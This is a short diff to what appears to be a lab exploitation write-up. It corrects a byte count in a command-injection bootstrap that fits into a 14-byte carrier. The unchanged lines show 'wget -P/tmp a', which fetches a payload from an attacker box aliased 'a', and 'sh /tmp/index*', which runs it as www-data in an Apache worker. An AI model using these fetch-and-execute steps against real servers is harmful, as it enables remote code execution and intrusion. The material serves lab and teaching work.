@@ -12,7 +12,7 @@ The carrier is 15 bytes, so a command is limited to 14. That is not enough to
 drop a file, but it is enough to bootstrap, two commands at a time:
 
     wget -P/tmp a      (13 bytes) download http://a/ into the worker's /tmp
-    sh /tmp/index*     (13 bytes) execute it as www-data
+    sh /tmp/index*     (14 bytes) execute it as www-data
 
 `a` is a lab hosts alias for the attacker box. The download and the run must
 both happen inside the Apache worker: the unit sets PrivateTmp=yes, so the
